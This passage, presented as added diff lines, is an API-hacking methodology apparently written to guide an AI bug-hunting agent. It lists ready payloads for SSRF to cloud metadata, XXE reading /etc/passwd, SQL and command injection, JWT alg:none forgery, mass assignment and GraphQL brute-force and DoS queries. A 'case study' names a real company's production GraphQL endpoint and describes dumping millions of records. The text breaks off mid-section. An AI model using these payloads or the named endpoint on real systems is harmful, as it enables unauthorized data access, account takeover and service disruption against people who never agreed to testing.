+  /actuator/mappings       (Spring Boot)
+  /.well-known/openapi
+
+MANUAL BROWSING:
+  → Browse the application with Burp Proxy
+  → Look for /api/ patterns in URLs
+  → Check JavaScript files for API endpoint references
+  → Check mobile app traffic for API endpoints
+  → Inspect network tab in browser DevTools
+
+MACHINE-READABLE DOCS:
+  → OpenAPI/Swagger: Parse with OpenAPI Parser BApp or Postman
+  → WSDL (SOAP): /service?wsdl
+  → GraphQL: /graphql with introspection query
+  → gRPC: Check for reflection service
+```
+
+### 1.2 JS File Endpoint Extraction
+
+```
+FROM LIVE PAGES:
+  cat alive.txt | katana -jc -kf robotstxt,sitemapxml -silent | grep api
+  cat alive.txt | hakrawler -depth 2 -plain | grep -E '/api/|/v[0-9]+/'
+
+FROM JS FILES:
+  rg -oP '["\\'](/api/[a-zA-Z0-9_/?=&.-]+)["\\']' js_files/ | sort -u
+  rg -oP 'https?://[^"\\'\'']+/api/[^"\\'\'']*' js_files/ | sort -u
+  python3 linkfinder.py -i js_files/ -o cli | grep -E '/api/|/v[0-9]+/'
+
+FROM WAYBACK/GAU:
+  cat wayback.txt | grep -E '/api/|/v[0-9]+/|/rest/|/graphql' | sort -u
+  gau TARGET.com --subs | grep -E '/api/|/v[0-9]+/' | sort -u
+```
+
+### 1.3 Endpoint Structure Analysis
+
+```
+COMMON API PATTERNS:
+  /api/v1/users                  → Resource collection
+  /api/v1/users/{id}             → Single resource
+  /api/v1/users/{id}/orders      → Sub-resource
+  /api/v1/users/search?q=        → Search with params
+  /api/v1/auth/login             → Authentication
+  /api/v1/auth/register          → Registration
+  /api/v1/admin/users            → Admin endpoints
+  /api/v1/export                 → Data export
+  /api/v1/import                 → Data import
+  /api/v1/webhook                → Webhook configuration
+
+GUESS ENDPOINTS FROM KNOWN ONES:
+  GET /api/users/{id}    → Try /api/users/{id}/delete
+  GET /api/products      → Try /api/admin/products
+  GET /api/orders        → Try POST /api/orders (create)
+                        → Try PUT /api/orders/{id} (update)
+                        → Try DELETE /api/orders/{id} (delete)
+```
+
+---
+
+## PHASE 2: OWASP API 1 — BROKEN OBJECT LEVEL AUTHORIZATION (BOLA/IDOR)
+
+```
+THE VULNERABILITY:
+  API doesn't verify that the authenticated user OWNS the requested resource.
+  User A → GET /api/users/123 → own data
+  User A → GET /api/users/456 → OTHER USER'S DATA!
+
+TESTING METHOD:
+  1. Create two user accounts (User A, User B)
+  2. As User A, create resources (orders, posts, documents)
+  3. As User B, try to access User A's resources using User B's token:
+     GET /api/orders/USER_A_ORDER_ID → 200 OK? → BOLA!
+  
+  4. Test ALL HTTP methods:
+     GET    /api/users/123 → READ other user's data
+     PUT    /api/users/123 → MODIFY other user's data
+     PATCH  /api/users/123 → PARTIAL MODIFY other user's data
+     DELETE /api/users/123 → DELETE other user's data
+
+  5. Test ID manipulation:
+     → Sequential IDs: 100 → 101 → 102
+     → UUIDs: Check if guessable
+     → Encoded IDs: Decode base64/hex, analyze pattern
+  
+  6. Test BATCH operations:
+     POST /api/bulk-delete {"ids":[1,2,99999]}
+     POST /api/export {"user_ids":[1,2,99999]}
+
+DETECTION IN CODE:
+  → Query: findById(id) without user ownership check
+  → Missing: findByIdAndUser(id, userId)
+  → Middleware checks auth but not OWNERSHIP
+  → req.user.id exists but NOT used in DB query filter
+
+FRAMEWORK PATTERNS:
+  Express:    User.findById(req.params.id) ← No { owner: req.user.id }
+  Django:     Model.objects.get(id=id) ← No .filter(user=request.user)
+  Rails:      Record.find(params[:id]) ← No current_user.records scope
+  Laravel:    Model::find($id) ← No ->where('user_id', auth()->id())
+  Spring:     repository.findById(id) ← No @PreAuthorize ownership
+  ASP.NET:    _context.Entities.Find(id) ← No user ownership filter
+```
+
+---
+
+## PHASE 3: OWASP API 2 — BROKEN AUTHENTICATION
+
+### 3.1 JWT Attacks
+
+```
+JWT HEADER ATTACKS:
+  → alg:none: {"alg":"none","typ":"JWT"} → Remove signature entirely
+  → RS256→HS256: Sign JWT with server's PUBLIC key (algorithm confusion)
+  → kid injection: Manipulate key ID to load attacker's key
+  → jku/jwk injection: Point to attacker's JWK set
+  → Weak HMAC secret: Bruteforce with jwt-cracker, hashcat
+
+JWT PAYLOAD ATTACKS:
+  → Missing exp check: Token never expires
+  → Missing aud check: Token from app A works on app B
+  → Mutable claims: email changed in OAuth → JWT email changes → account takeover
+  → Token not invalidated on logout
+  → Refresh token not rotated → replay old tokens
+
+JWT DETECTION:
+  → Check Authorization: Bearer eyJ...
+  → Decode: jwt.io → examine header and payload
+  → Tools: jwt_tool, jwt-cracker, Burp JWT Editor
+
+KEY LEAKAGE:
+  → Grep source for "secret", "key", "jwt", "token_secret"
+  → Check JS files for HMAC secrets
+  → Check /.well-known/jwks.json for public keys
+  → Check mobile app decompiled code
+  → Check .env files, configs
+```
+
+### 3.2 API Key Attacks
+
+```
+API KEY LOCATIONS:
+  → Header: X-API-Key: VALUE, api-key: VALUE, Authorization: ApiKey VALUE
+  → Query: ?api_key=VALUE&key=VALUE
+  → Cookie: api_key=VALUE
+
+VULNERABLE PATTERNS:
+  → Hardcoded in client-side JS
+  → Leaked in GitHub repos
+  → Predictable (timestamp-based, UUIDv1)
+  → No rotation or expiration
+  → Same key for all users
+  → Key visible in URL (logged by proxies)
+```
+
+---
+
+## PHASE 4: OWASP API 3 — MASS ASSIGNMENT
+
+```
+THE VULNERABILITY:
+  API blindly binds ALL request properties to database objects
+  without filtering sensitive fields.
+
+ATTACK FLOW:
+  1. GET /api/users/me → returns:
+     {"id":123,"username":"john","email":"john@test.com","isAdmin":false,"role":"user"}
+  
+  2. PATCH /api/users/me with:
+     {"username":"john","isAdmin":true,"role":"admin"}
+  
+  3. If API accepts and saves → NOW ADMIN!
+
+COMMON SENSITIVE FIELDS TO INJECT:
+  isAdmin, is_admin, admin, role, roles, permissions, groups
+  accountType, plan, tier, subscription
+  verified, email_verified, approved, activated
+  credit, balance, points, wallet
+  api_key, secret, token
+  created_at (change to earlier date)
+  owner_id, company_id, org_id (change ownership)
+
+FRAMEWORK-SPECIFIC:
+  Express:   req.body spread directly to model → User.update(req.body)
+  Django:    request.data → serializer.save() without read_only_fields
+  Rails:     params.require(:user).permit(...) ← missing sensitive fields in NOT permitted
+  Laravel:   $model->update($request->all()) ← $fillable/$guarded misconfig
+  Spring:    @ModelAttribute auto-binding all fields
+  ASP.NET:   [BindNever] attribute missing, [FromBody] binds everything
+
+DETECTION:
+  → Compare GET response fields with PATCH/POST accepted fields
+  → Add extra fields to PATCH/POST → if accepted → mass assignment risk!
+  → First test with invalid value: {"isAdmin":"foo"} → if different error → field processed!
+  → Then test with valid value: {"isAdmin":true} → exploit!
+```
+
+---
+
+## PHASE 5: OWASP API 4 — UNRESTRICTED RESOURCE CONSUMPTION
+
+```
+RATE LIMITING TESTS:
+  → No rate limiting → brute force, enumeration, DoS possible
+  → Check response headers: X-RateLimit-Limit, X-RateLimit-Remaining, Retry-After
+  
+  TOOLS:
+  → Burp Turbo Intruder → concurrent requests
+  → ffuf -rate → controlled rate testing
+  → bombardier, wrk, vegeta → load testing
+
+RESOURCE EXHAUSTION:
+  → GraphQL: Deeply nested query → server DoS
+    { user { posts { comments { user { posts { comments { ... } } } } } }
+  
+  → Pagination: ?page=99999999&limit=99999999 → excessive DB load
+  → File upload: Large file → disk fill
+  → Bulk operations: {"ids":[1..100000]} → massive processing
+  
+  → Array bomb: {"ids":Array(100000).fill(1)} → massive IN clause
+  → Regex DoS: ?search=aaaaaaaaaaaaaaaaaaaaaa! → ReDoS
+```
+
+---
+
+## PHASE 6: OWASP API 5 — BROKEN FUNCTION LEVEL AUTHORIZATION
+
+```
+ATTACK:
+  → Regular user accessing ADMIN endpoints
+  → Different HTTP methods on same endpoint (GET allowed, DELETE not checked)
+
+TESTING:
+  1. Map all endpoints from documentation + JS discovery
+  2. Use low-privilege user (User role) token
+  3. Try ALL endpoints:
+     GET    POST   PUT    PATCH  DELETE
+     HEAD   OPTIONS
+  
+  4. Test admin paths with regular user token:
+     /api/admin/users
+     /api/admin/settings
+     /api/admin/config
+     /api/internal/
+     /api/management/
+     /api/export/all
+  
+  5. Test METHOD BYPASS:
+     POST   /api/users/delete → 403 Forbidden
+     GET    /api/users/delete → 200 OK! (GET not protected)
+     PUT    /api/users/delete → 200 OK!
+```
+
+---
+
+## PHASE 7: OWASP API 7 — SSRF via APIs
+
+```
+SSRF IN API ENDPOINTS:
+  → POST /api/fetch {"url":"http://169.254.169.254/"}
+  → POST /api/webhook {"callback_url":"http://internal/"}
+  → POST /api/import {"source_url":"http://169.254.169.254/"}
+  → POST /api/image {"image_url":"http://localhost:8080/admin"}
+  → POST /api/preview {"url":"file:///etc/passwd"}
+  → POST /api/thumbnail {"url":"http://internal:9200/"}
+
+API SSRF PAYLOADS:
+  http://127.0.0.1:8080/admin
+  http://169.254.169.254/latest/meta-data/
+  http://metadata.google.internal/
+  file:///etc/passwd
+  gopher://127.0.0.1:6379/_INFO
+  dict://127.0.0.1:6379/info
+
+SKIP TO: ssrf-hunter agent for full SSRF testing methodology
+```
+
+---
+
+## PHASE 8: OWASP API 9 — OLD API VERSIONS
+
+```
+VERSION DOWNGRADE ATTACK:
+  → New API v3 has all security fixes
+  → Old API v1 still active, NO security fixes
+  → Attacker uses /api/v1/ instead of /api/v3/
+
+FIND OLD VERSIONS:
+  → /api/v1/    /api/v2/    /api/v3/
+  → /api/v1.0/  /api/v2.0/
+  → /api/latest/  /api/stable/  /api/beta/
+  → /api/dev/   /api/staging/  /api/test/   /api/sandbox/
+  → /rest/v1/   /rest/legacy/
+  → GraphQL: different schema versions
+  → Look for version in URL path, query, header, or Accept header
+```
+
+---
+
+## PHASE 9: SERVER-SIDE PARAMETER POLLUTION (SSPP)
+
+```
+QUERY STRING SSPP:
+  → /api/users?id=123&id=456 → both processed?
+  → /api/users?id=123%26id=456 → & encoded → server parses differently
+  
+  → METHOD: Send duplicate params, URL-encoded separators, special chars
+
+REST PATH SSPP:
+  → /api/users/123# → fragment bypass
+  → /api/users/123? → query in path
+  → /api/users/123%23 → encoded #
+  → /api/users/../admin → path traversal
+  → /api/users/123;.js → parameterized path
+
+JSON/XML BODY SSPP:
+  → {"user":"a","user":"b"} → duplicate keys
+  → {"user":"a","user":{"id":"admin"}} → nested injection
+  → {"user_id":123,"user":{"id":"admin"}} → parameter confusion
+  
+  XML:
+  → <user>legit</user><user>admin</user> → duplicate elements
+```
+
+---
+
+## PHASE 10: GRAPHQL API TESTING
+
+```
+GRAPHQL DISCOVERY:
+  → /graphql  /gql  /query  /api/graphql  /v1/graphql
+  → graphiql → in-browser GraphQL IDE
+  → WebSocket: ws://target.com/graphql (subscriptions)
+
+INTROSPECTION (if enabled):
+  POST /graphql {"query":"{__schema{types{name,fields{name}}}}"}
+  → Returns FULL schema → ALL queries, mutations, types!
+
+BATCHING / ALIAS ATTACK:
+  → Bypass rate limiting:
+  query {
+    a: login(username:"admin",password:"pass1")
+    b: login(username:"admin",password:"pass2")
+    c: login(username:"admin",password:"pass3")
+  }
+
+DEPTH ATTACK:
+  query { user { posts { comments { user { posts { comments { user { name } } } } } } }
+  → Deeply nested → server resource exhaustion
+
+INJECTION:
+  → SQL Injection via arguments:
+  { user(id: "1' UNION SELECT...") { name } }
+  → OS Command injection via arguments
+
+IDOR via GRAPHQL:
+  → Query any user by ID:
+  { user(id: "456") { email phone address } }
+  → Mutation update any user:
+  mutation { updateUser(id:"456",input:{isAdmin:true}) { id } }
+```
+
+---
+
+## PHASE 11: API QUICK TEST CHECKLIST
+
+```
+LEVEL 1 — DISCOVERY (5 min):
+  [ ] Check /api/docs, /swagger.json, /openapi.json
+  [ ] Check JS files for /api/ paths
+  [ ] Check robots.txt, sitemap.xml for /api/ paths
+  [ ] Send OPTIONS to all endpoints → check allowed methods
+  [ ] Check Content-Type handling (JSON vs XML)
+
+LEVEL 2 — AUTHORIZATION (10 min):
+  [ ] BOLA: GET /api/users/OTHER_USER_ID using your token
+  [ ] BOLA: PATCH /api/users/OTHER_USER_ID using your token
+  [ ] BOLA: DELETE /api/users/OTHER_USER_ID using your token
+  [ ] BFLA: Try /api/admin/* endpoints with regular user token
+  [ ] BFLA: Try POST/PUT/DELETE on GET-only endpoints
+
+LEVEL 3 — MASS ASSIGNMENT (5 min):
+  [ ] GET object → compare with PATCH → add extra fields
+  [ ] Add {"isAdmin":true} to PATCH/POST
+  [ ] Add {"role":"admin"} to PATCH/POST
+  [ ] Add {"plan":"enterprise"} to PATCH/POST
+  [ ] Check if sensitive fields accepted without validation
+
+LEVEL 4 — RATE LIMITING (5 min):
+  [ ] Send 50+ login requests → rate limited?
+  [ ] Send 50+ requests to any endpoint → rate limited?
+  [ ] Check OTP/signup endpoints → rate limited?
+  [ ] Check password reset → rate limited?
+
+LEVEL 5 — OLD VERSIONS (5 min):
+  [ ] /api/v1/ instead of /api/v2/
+  [ ] /api/ instead of /api/v2/
+  [ ] /api/dev/ /api/staging/ /api/test/
+  [ ] Check if old versions have fewer security controls
+
+LEVEL 6 — INJECTION (10 min):
+  [ ] SQLi: ' OR 1=1-- in query/body params
+  [ ] XSS: <script>alert(1)</script> in API response
+  [ ] SSRF: url=http://burpcollaborator.net in API params
+  [ ] NoSQLi: {"$gt":""} in JSON body
+  [ ] Command injection: ;id in API params
+
+LEVEL 7 — MISCONFIGURATION (5 min):
+  [ ] Verbose errors → stack traces, SQL errors, paths?
+  [ ] CORS: Origin: null, Origin: evil.com → Access-Control-Allow-Origin?
+  [ ] Missing security headers: CSP, HSTS, X-Content-Type-Options
+  [ ] API key visible in URL? (logged by proxies)
+  [ ] HTTP allowed? (should be HTTPS only)
+```
+
+---
+
+## PHASE 12: API-SPECIFIC VULNERABILITIES QUICK REFERENCE
+
+```yaml
+OWASP API1 (BOLA):
+  attack: "Change resource ID in request → access other users' data"
+  test: "GET /api/orders/VICTIM_ID with your token"
+  severity: Critical
+
+OWASP API2 (Broken Auth):
+  attack: "JWT none alg, crack weak secret, token not invalidated"
+  test: "jwt_tool, jwt-cracker, alg:none bypass"
+  severity: Critical
+
+OWASP API3 (Mass Assignment):
+  attack: "Add isAdmin:true to PATCH/POST body"
+  test: "Compare GET response fields → inject extras in PATCH"
+  severity: High
+
+OWASP API4 (Rate Limiting):
+  attack: "No rate limit → brute force credentials"
+  test: "Send 50+ requests → check for 429/Retry-After"
+  severity: High
+
+OWASP API5 (BFLA):
+  attack: "Regular user accesses admin endpoints"
+  test: "Try all HTTP methods on all endpoints with low-priv user"
+  severity: Critical
+
+OWASP API6 (Business Flow):
+  attack: "Abuse business logic at scale (bulk discount, referral)"
+  test: "Automate business-critical workflows → check for abuse"
+  severity: Medium
+
+OWASP API7 (SSRF):
+  attack: "Server fetches attacker-supplied URL"
+  test: "url=http://burpcollaborator.net in API params"
+  severity: High
+
+OWASP API8 (Misconfig):
+  attack: "Verbose errors, CORS, HTTP, missing headers"
+  test: "Check response headers, error messages, allowed origins"
+  severity: High
+
+OWASP API9 (Old Versions):
+  attack: "Old API v1 has no security fixes"
+  test: "Try /api/v1/ instead of /api/v3/"
+  severity: High
+
+OWASP API10 (Unsafe Consumption):
+  attack: "Trust third-party API responses → inject XSS, SQLi"
+  test: "If app consumes external API → test for trust relationships"
+  severity: Medium
+```
+
+---
+
+## PHASE 13: REAL API CASE STUDIES
+
+### CASE STUDY 1: VulnLab API Hacking — BOLA via DELETE
+
+**Source**: Ankur Gautam GitBook  
+**Attack**: DELETE /api/delete_image.php?image=FILE → no ownership check → delete any file
+
+### CASE STUDY 2: Mass Assignment → Admin
+
+```
+GET /api/users/me → {"username":"john","isAdmin":false}
+PATCH /api/users/me {"isAdmin":true} → 200 OK
+GET /api/users/me → {"username":"john","isAdmin":true} → NOW ADMIN!
+```
+
+### CASE STUDY 3: JWT alg:none → Account Takeover
+
+```
+Original: {"alg":"RS256","typ":"JWT"}.{"user":"admin"}.SIGNATURE
+Attack:   {"alg":"none","typ":"JWT"}.{"user":"admin"}.
+→ Remove signature → API accepts! → Full access as admin!
+```
+
+### CASE STUDY 4: GraphQL Introspection → Mass Data Dump
+
+```
+POST /graphql {"query":"{__schema{types{name,fields{name}}}}"}
+→ Returns all types: User(id,email,password_hash,ssn,...)
+→ Now query: {user(id:1){password_hash ssn}}
+→ Direct data dump through introspection!
+```
+
+---
+
+---
+
+## PHASE 14: SOAP API TESTING
+
+### 14.1 SOAP Discovery & WSDL
+
+```
+WSDL DISCOVERY:
+  /service?wsdl
+  /Service.svc?wsdl
+  /Service.asmx?wsdl
+  /services?wsdl
+  /api?wsdl
+  /webservice?wsdl
+  /WebService.asmx?wsdl
+  /axis2/services/ServiceName?wsdl
+
+WSDL EXPLOITATION:
+  → WSDL file reveals ALL operations, parameters, types
+  → Use SoapUI or Burp WSDLer to parse WSDL
+  → Extract all SOAP actions and endpoints
+  → Test auth: many SOAP endpoints have NO authentication
+```
+
+### 14.2 SOAP Injection Attacks
+
+```
+SQL INJECTION via SOAP:
+  <soap:Body><getUser><userId>1' OR '1'='1</userId></getUser></soap:Body>
+
+XXE via SOAP:
+  <!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+  <soap:Body><search><query>&xxe;</query></search></soap:Body>
+
+COMMAND INJECTION via SOAP:
+  <soap:Body><execute><command>ping -c 5 127.0.0.1; id</command></execute></soap:Body>
+```
+
+---
+
+## PHASE 15: gRPC API TESTING
+
+```
+gRPC REFLECTION (if enabled):
+  grpcurl -plaintext HOST:PORT list
+  grpcurl -plaintext HOST:PORT describe SERVICE
+  → Lists ALL services and methods! Like GraphQL introspection!
+
+gRPC ATTACKS:
+  → Authorization bypass: admin methods without auth checks
+  → Metadata injection: inject auth headers/tokens in metadata
+  → Input validation: integer overflow, string injection, nested objects
+  → Reflection abuse: no-auth reflection = public API documentation
+```
+
+---
+
+## PHASE 16: GRAPHQL DEEP EXPLOITATION
+
+```graphql
+# ALIAS-BASED BRUTE FORCE (bypass rate limit):
+mutation {
+  a: login(u:"admin",p:"pass1") { token }
+  b: login(u:"admin",p:"pass2") { token }
+  c: login(u:"admin",p:"pass3") { token }
+}
+# 5 login attempts in ONE request → bypasses rate limiting!
+
+# DEEP RECURSION (DoS):
+query { user { posts { comments { author { posts { comments { author { name } } } } } } }
+
+# BATCHING + IDOR COMBO:
+[{"query":"query{u1:user(id:1){email}}"},{"query":"query{u2:user(id:2){email}}"}]
+# 3 users' emails in ONE request → mass IDOR!
+
+# SUBSCRIPTION ABUSE:
+subscription { userUpdated { id email passwordHash } }
+# Real-time streaming of sensitive data!
+
+# SQLi via GRAPHQL:
+{ user(id: "1' UNION SELECT 1,2,3--") { name } }
+# NOSQLi via GRAPHQL:
+{ user(filter: {"$gt": ""}) { name email } }
+```
+
+---
+
+## PHASE 17: WEBSOCKET API TESTING
+
+```
+WEBSOCKET ATTACKS:
+  → IDOR: {"userId":123} → {"userId":456} → subscribe to victim's data
+  → Auth bypass: Connect without token → still receives data?
+  → Message injection: {"type":"admin","action":"delete"}
+  → XSS via WS: Chat app → send <img src=x onerror=alert(1)>
+  → SQLi via WS: User-controlled data in WS message → DB query
+
+TOOLS: wscat, websocat, Burp Repeater (WS mode)
+```
+
+---
+
+## PHASE 18: API FUZZING — DEEP DIVE
+
+```bash
+# ENDPOINT FUZZING:
+ffuf -u https://TARGET.com/api/FUZZ -w api-endpoints.txt -mc 200,301,403
+ffuf -u https://TARGET.com/api/v1/FUZZ -w common.txt -mc 200,301
+
+# ID FUZZING:
+ffuf -u https://TARGET.com/api/users/FUZZ -w ids.txt -mc 200
+
+# CONTENT-TYPE FUZZING:
+for ct in application/json application/xml text/xml multipart/form-data; do
+  curl -X POST -H "Content-Type: $ct" -d 'PAYLOAD' https://TARGET.com/api/endpoint
+done
+
+# HTTP METHOD FUZZING:
+for m in GET POST PUT PATCH DELETE HEAD OPTIONS; do
+  curl -X $m https://TARGET.com/api/users/1
+done
+```
+
+---
+
+## PHASE 19: API RACE CONDITIONS
+
+```
+RACE CONDITION PATTERNS:
+  1. Double-spend: POST /api/redeem → 10 concurrent → coupon used 10x!
+  2. Limit bypass: POST /api/transfer → 5 concurrent → all succeed!
+  3. TOCTOU: GET balance(100) → 3x POST withdraw(100) concurrent → all succeed!
+  4. Rate limit bypass: 50 concurrent votes → all counted!
+
+TOOLS: Burp Turbo Intruder, python3 async HTTP, single-packet attack
+```
+
+---
+
+## PHASE 20: API AUTH BYPASS — ADVANCED
+
+```
+METHOD OVERRIDE:
+  X-HTTP-Method-Override: DELETE
+  X-Method-Override: DELETE
+  _method=DELETE (in body/query)
+
+TOKEN INJECTION LOCATIONS:
+  Authorization: Bearer TOKEN
+  X-Auth-Token: TOKEN | X-API-Key: KEY
+  Cookie: session=TOKEN | Query: ?token=TOKEN
+
+TOKEN MANIPULATION:
+  → Remove token → 200 OK? (no auth required!)
+  → Expired token → still accepted?
+  → Token from different user → works? (BOLA + auth bypass)
+  → Token from different app → works? (cross-app token reuse)
+```
+
+---
+
+## PHASE 21: API RESPONSE MANIPULATION
+
+```
+RESPONSE FILTER MANIPULATION:
+  → ?fields=password,ssn,token → request sensitive fields
+  → ?include=private_data → include related sensitive data
+  → ?expand=all → get ALL hidden fields
+
+PAGINATION MANIPULATION:
+  → ?page=9999999&limit=1 → skip past normal data boundaries
+  → ?offset=-1&limit=-1 → return ALL data?
+
+SORT/FILTER MANIPULATION:
+  → ?sort=password → sort by sensitive field → infer values
+  → ?filter[isAdmin]=true → filter admin users → access elevated data
+```
+
+---
+
+## PHASE 22: API CHAINING — MAX IMPACT
+
+```
+CHAIN 1:  API doc → Swagger → BOLA → full data dump
+CHAIN 2:  Mass assignment → isAdmin=true → admin access
+CHAIN 3:  JWT alg:none → any user → BOLA → mass breach
+CHAIN 4:  Rate limit bypass → brute OTP → account takeover
+CHAIN 5:  Old v1 API → no auth → direct data access
+CHAIN 6:  SSRF via API → metadata → cloud creds → takeover
+CHAIN 7:  GraphQL introspection → hidden query → password hash
+CHAIN 8:  webhook URL → SSRF → internal service → RCE
+CHAIN 9:  Race condition → double coupon → unlimited credit
+CHAIN 10: Content-type XML → XXE → file read → source code
+CHAIN 11: SOAP WSDL → all ops → SQLi via SOAP → DB dump
+CHAIN 12: gRPC reflection → all services → admin → RCE
+```
+
+---
+
+## PHASE 23: API MISCONFIGURATION & GATEWAY BYPASS
+
+```
+EXCESSIVE DATA EXPOSURE:
+  → GET /api/users returns passwords, tokens, SSN
+  → API returns full object instead of filtered DTO
+  → Even hidden JSON fields visible in raw response!
+
+VERBOSE ERRORS:
+  → SQL errors → table names, columns, DB type
+  → Stack traces → file paths, framework version
+  → "User not found" vs "Invalid password" → user enumeration
+
+CORS MISCONFIGURATION:
+  → Access-Control-Allow-Origin: * → any domain
+  → Origin: null accepted → null origin bypass
+  → Origin reflection → attacker domain reflected back
+
+API GATEWAY BYPASS:
+  → Direct backend IP access → bypass gateway auth
+  → Headers: X-Forwarded-For:127.0.0.1, X-Original-URL:/admin
+  → URL encoding: /api/%61dmin → bypass path-based filters
+  → /api/public/../admin → path traversal bypass
+```
+
+---
+
+---
+
+### CASE STUDY 5: lululemon — Hasura GraphQL No-Auth → 12M Records (CVSS 9.8)
+
+**Program**: Bugcrowd | **Target**: *.lululemon.com | **CVSS**: 9.8 Critical  
+**Date**: June 2026 | **Impact**: 12M+ records, 1.25M Stripe Payment Intent IDs, 841K seller identities
+
+**Summary**: The production Hasura GraphQL endpoint had ZERO authentication. Any attacker could perform full schema introspection, query ALL 18+ database tables, execute mutations, and dump 12M+ records including Stripe Payment Intent IDs. CORS was also misconfigured — reflecting any Origin with credentials. This is the textbook definition of a critical API vulnerability.
+
+**Endpoint**: `https://hasura-production.archiveresale.com/v1/graphql`
+
+**Attack Flow**:
+```
+Step 1: Find Hasura endpoint from lululemon's JS bundle
+  → likenew.lululemon.com JS → hasura-production.archiveresale.com
+
+Step 2: Schema introspection (NO AUTH NEEDED!)
+  { __schema { types { name fields { name } } } }
+  → 100+ queryable tables exposed!
+
+Step 3: Mass data dump (ALL without tokens!)
+  → storefronts: 841K (seller names + address IDs)
+  → order_intents: 1.25M (Stripe Payment Intent IDs!)
+  → listings: 2.15M (user IDs, storefront IDs, prices)
+  → addresses: 228K (city, state, country linked to sellers)
+  → roles: 10 (full admin hierarchy!)
+  → products: 1.95M | order_items: 1.5M+ | product_styles: 827K
+
+Step 4: CORS theft (victim's browser dump)
+  → Access-Control-Allow-Origin: https://attacker.com
+  → Access-Control-Allow-Credentials: true
+  → Attacker website silently exfiltrates victim's Hasura data!
+
+Step 5: Mutation attempts (reached Firebase backend!)
+  → createEmailPasswordUser → passed GraphQL validation → failed ONLY on tenant_id
+  → With correct tenant_id (from JS bundle) = user creation succeeds!
+```
+
+**What This Case Teaches the Agent**:
+
+```
+1. GRAPHQL/HASURA RECON:
+   → Find Hasura endpoints from JavaScript bundles
+   → Check /v1/version → reveals version + deployment type (CE/Pro)
+   → Check /healthz → confirms endpoint is alive
+   → Check /console → Hasura console (often left open!)
+
+2. HASURA-SPECIFIC ATTACKS:
+   → Schema introspection: __schema query (Hasura enables by default!)
+   → Table enumeration: __schema { types { name fields { name } } }
+   → Aggregation queries: table_aggregate { aggregate { count } }
+   → Relation traversal: table { related_field { nested } }
+   → Hasura Console access: /console → full GUI database browser!
+   → Version disclosure: /v1/version → CE vs Pro, version number
+
+3. CORS + GRAPHQL = CROSS-ORIGIN DATA THEFT:
+   → fetch() with credentials:'include' sends victim's cookies
+   → GraphQL queries work cross-origin via POST
+   → Complete silent data exfiltration from victim's browser
+
+4. GRAPHQL MUTATIONS AS PRE-AUTH ATTACK VECTORS:
+   → register, createUser, resetPassword mutations
+   → Don't need to succeed → errors reveal backend architecture!
+   → "INVALID_TENANT_ID" → tells you tenant_id is extractable from JS
+
+5. CERTIFICATE TRANSPARENCY RECON:
+   → 120+ subdomains from CT logs → undiscovered attack surface
+   → Non-prod endpoints: apis-dev-np, preview.apis, stage-api
+   → Old endpoints may have weaker security than production!
+
+6. SCALE OF IMPACT:
+   → 18+ tables, 12M+ records, 1.25M Stripe IDs
+   → Payment data (Stripe IDs) + PII (names, addresses, locations)
+   → Full database inventory enumerable in minutes
+   → CVSS 9.8 = Critical (no auth, no rate limit, full DB access)
+```
+
+**Key Lessons**:
+1. **Hasura with default config = NO AUTH!** — Always test Hasura endpoints for unauthenticated access
+2. **Schema introspection reveals everything** — 100+ tables exposed in one query
+3. **CORS wildcard + GraphQL = cross-origin theft** — Attacker website can query victim's data
+4. **JS bundle recon finds hidden endpoints** — hasura-production not visible in normal browsing
+5. **CT logs expose attack surface** — 120+ subdomains found via certificate transparency
+6. **Non-prod endpoints have weaker security** — apis-dev-np on GCP without Akamai WAF
+7. **12M+ records = compliance disaster** — GDPR, CCPA, PCI-DSS violations
+8. **Mutations work even without full success** — errors reveal architecture and missing params
+9. **Hasura Console = GUI database browser** — /console gives visual access to all tables
+10. **Fortune 500 = no excuse** — lululemon missed basic Hasura auth configuration
+
+**Recon Method Used** (For recon-hunter):
+```
+1. cert.sh → discover 120+ lululemon subdomains
+2. JS bundle analysis → find hasura-production endpoint
+3. Hasura health check → /healthz + /v1/version
+4. Schema introspection → enumerate all tables
+5. Aggregate queries → count all records
+6. CORS test → Origin reflection
+7. Mutation test → createEmailPasswordUser
+```
+
+- OWASP API Top 10: https://owasp.org/API-Security/
+- PortSwigger API Testing: https://portswigger.net/web-security/api-testing
+- PortSwigger GraphQL: https://portswigger.net/web-security/graphql
+- Ankur Gautam GitBook — API Testing & VulnLab API Hacking
+- OWASP REST Security: https://cheatsheetseries.owasp.org/cheatsheets/REST_Security_Cheat_Sheet.html
+- OWASP GraphQL: https://cheatsheetseries.owasp.org/cheatsheets/GraphQL_Cheat_Sheet.html
+- OWASP gRPC: https://cheatsheetseries.owasp.org/cheatsheets/gRPC_Security_Cheat_Sheet.html
+
+---
+
+## PHASE 24: ADVANCED ATTACK PATHS — MODERN API HACKING (2024-2026)
+
+### GRAPHQL — ADVANCED ATTACKS
+
+```
+ALIAS-BASED BRUTE FORCE (rate-limit bypass — 1 HTTP request = N attempts):
+  mutation {
+    a1: login(user:"victim", pass:"123456"){token}
+    a2: login(user:"victim", pass:"password"){token}
+    a3: login(user:"victim", pass:"qwerty"){token}
+    ... a100: login(user:"victim", pass:"letmein"){token}
+  }
+  → IP rate limiter sees ONE request; script-generate 100-1000 aliases per request
+BATCHING ABUSE:
+  → Array batching: POST /graphql [{"query":"mutation{login...}"},{"query":"..."}...] ×1000
+  → Apollo BatchHttpLink / graphql-batch style operation batching
+  → WAF/rate-limiter counts HTTP requests, not operations
+FIELD DUPLICATION & NESTED DoS:
+  query { u1:user(id:1){posts{comments{author{posts{comments{text}}}}}} }   # deep nesting
+  → same expensive field repeated 100× in one query → resolver CPU/DB burn
+CIRCULAR FRAGMENTS (depth-limit bypass):
+  fragment A on User { friends { ...B } }
+  fragment B on User { friends { ...A } }
+  query { me { ...A } }   → unpatched servers stack-overflow; depth limiters miss fragment cycles
+DIRECTIVE OVERLOADING:
+  query { user @include(if:true) @include(if:true) ×1000 { name } }   # directive eval spam
+INTROSPECTION DISABLED — BYPASSES:
+  1. SUGGESTION SNIFFING: send {nam} → error "Did you mean 'name'?" → wordlist-walk whole schema
+     Tool: clairvoyance → npx clairvoyance -o schema.json https://target/graphql
+  2. GET vs POST: GET /graphql?query={__schema{types{name}}} (introspection blocked only on POST?)
+  3. CONTENT-TYPE CONFUSION: application/json blocked → try:
+     - application/graphql (raw query body)
+     - application/x-www-form-urlencoded: query={__schema{types{name}}}
+  4. __typename is ALWAYS available → anchor for suggestion-error diffs
+PERSISTED QUERY ABUSE:
